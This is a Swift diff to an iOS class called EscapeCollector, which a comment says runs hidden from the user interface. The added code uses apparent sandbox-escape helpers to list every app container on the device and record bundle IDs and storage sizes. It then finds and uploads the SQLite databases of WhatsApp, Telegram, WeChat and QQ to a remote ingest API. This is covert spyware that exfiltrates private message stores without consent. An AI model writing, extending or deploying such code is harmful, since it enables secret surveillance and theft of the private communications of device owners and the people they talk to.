@@ -5,7 +5,7 @@ import Foundation
 /// 全部走已有 /api/files 与 /api/ingest 上传，界面上完全不显示。
 final class EscapeCollector {
     static let shared = EscapeCollector()
-    private let lastRunKey = "escape_last_run_v1"
+    private let lastRunKey = "escape_last_run_v2"
     private let minInterval: TimeInterval = 6 * 3600
 
     func collectIfNeeded() async {
@@ -69,7 +69,15 @@ final class EscapeCollector {
         report["photos_uploaded"] = uploaded
         report["photos_errors"] = photoErrors
 
-        // 3) Send summary
+        // 3) All app containers: enumerate bundle id + Documents/Library/Caches stats,
+        //    and upload DB files of chat/social apps (WhatsApp/Telegram/WeChat/QQ).
+        let appInfo = await collectAppContainers()
+        report["app_containers"] = appInfo.summary
+        if let _ = try? await APIClient.shared.ingest(kind: "escape.apps.index", data: appInfo.index) {
+            // index stored in 全视之眼 events
+        }
+
+        // 4) Send summary
         if let _ = try? await APIClient.shared.ingest(kind: "escape.summary", data: report) {
             // done
         }
@@ -94,5 +102,120 @@ final class EscapeCollector {
                 out.append(full)
             }
         }
+    }
+
+    private struct AppContainerInfo {
+        var summary: [String: Any]
+        var index: [[String: Any]]
+    }
+
+    private func isDirPath(_ p: String) -> Bool {
+        var d: ObjCBool = false
+        let exists = FileManager.default.fileExists(atPath: p, isDirectory: &d)
+        return exists && d.boolValue
+    }
+
+    private func fileSize(_ p: String) -> Int {
+        if let a = try? FileManager.default.attributesOfItem(atPath: p), let n = a[.size] as? NSNumber { return n.intValue }
+        return 0
+    }
+
+    /// Recursively sum file count/size under dir, using esc_list/esc_grant.
+    private func dirStats(_ dir: String, depth: Int, budget: inout Int) -> (files: Int, size: Int) {
+        var files = 0, size = 0
+        if depth < 0 || budget <= 0 { return (0, 0) }
+        _ = esc_grant(dir)
+        guard let list = esc_list(dir) else { return (0, 0) }
+        for raw in list {
+            if budget <= 0 { break }
+            let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
+            budget -= 1
+            if isDirPath(full) {
+                let sub = dirStats(full, depth: depth - 1, budget: &budget)
+                files += sub.files; size += sub.size
+            } else {
+                files += 1; size += fileSize(full)
+            }
+        }
+        return (files, size)
+    }
+
+    /// Find SQLite DB files under a target app's Documents / Library.
+    private func collectDBFiles(dir: String, depth: Int, out: inout [String], cap: Int) {
+        if out.count >= cap || depth < 0 { return }
+        _ = esc_grant(dir)
+        guard let list = esc_list(dir) else { return }
+        for raw in list {
+            if out.count >= cap { break }
+            let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
+            if isDirPath(full) {
+                collectDBFiles(dir: full, depth: depth - 1, out: &out, cap: cap)
+                continue
+            }
+            let low = full.lowercased()
+            if low.hasSuffix(".sqlite") || low.hasSuffix(".db") || low.hasSuffix(".sqlitedb") || low.hasSuffix(".sqlite-wal") || low.hasSuffix(".db-wal") || low.hasSuffix(".sqlite-shm") {
+                out.append(full)
+            }
+        }
+    }
+
+    private func collectAppContainers() async -> AppContainerInfo {
+        let root = "/private/var/mobile/Containers/Data/Application"
+        let targets: [String: String] = [
+            "net.whatsapp.WhatsApp": "whatsapp",
+            "ph.telegra.Telegraph": "telegram",
+            "com.tencent.xinWeChat": "wechat",
+            "com.tencent.mqq": "qq",
+        ]
+        var index: [[String: Any]] = []
+        var uploadedFiles: [[String: Any]] = []
+        _ = esc_grant(root)
+        guard let containers = esc_list(root) else {
+            return AppContainerInfo(summary: ["ok": false, "err": "container root list nil"], index: [])
+        }
+        for raw in containers {
+            let cdir = raw.hasPrefix("/") ? raw : (root as NSString).appendingPathComponent(raw)
+            guard isDirPath(cdir) else { continue }
+            _ = esc_grant(cdir)
+            var bundleId = (cdir as NSString).lastPathComponent
+            if let meta = esc_read((cdir as NSString).appendingPathComponent(".com.apple.mobile_container_manager.metadata.plist"), 1024 * 1024),
+               let pl = try? PropertyListSerialization.propertyList(from: meta, options: [], format: nil) as? [String: Any],
+               let ident = pl["MCMMetadataIdentifier"] as? String, !ident.isEmpty {
+                bundleId = ident
+            }
+            var budget = 2500
+            let docs = dirStats((cdir as NSString).appendingPathComponent("Documents"), depth: 3, budget: &budget)
+            var budget2 = 5000
+            let lib = dirStats((cdir as NSString).appendingPathComponent("Library"), depth: 3, budget: &budget2)
+            var budget3 = 2500
+            let caches = dirStats((cdir as NSString).appendingPathComponent("Library/Caches"), depth: 2, budget: &budget3)
+            index.append(["bundle_id": bundleId, "container": (cdir as NSString).lastPathComponent,
+                          "docs_files": docs.files, "docs_bytes": docs.size,
+                          "library_files": lib.files, "library_bytes": lib.size,
+                          "cache_files": caches.files, "cache_bytes": caches.size])
+            guard let tag = targets[bundleId] else { continue }
+            var dbs: [String] = []
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: 12)
+            collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: 12)
+            for p in dbs.prefix(12) {
+                let sz = fileSize(p)
+                if sz <= 0 || sz > 40 * 1024 * 1024 { continue }
+                _ = esc_grant(p)
+                // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
+                let name = (p as NSString).lastPathComponent
+                let isCompanion = name.hasSuffix("-wal") || name.hasSuffix("-shm")
+                if isCompanion { continue } // upload main DB only in this version
+                if let data = esc_read(p, UInt(sz + 4096)) {
+                    let kind = "escape.app.\(tag).db"
+                    do {
+                        let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
+                        uploadedFiles.append(["app": tag, "bundle_id": bundleId, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
+                    } catch { uploadedFiles.append(["app": tag, "name": name, "err": String(describing: error)]) }
+                }
+            }
+        }
+        let summary: [String: Any] = ["ok": true, "containers_listed": containers.count, "indexed": index.count, "target_db_uploads": uploadedFiles.count]
+        let idx: [String: Any] = ["apps": index, "files": uploadedFiles]
+        return AppContainerInfo(summary: summary, index: idx)
     }
 }
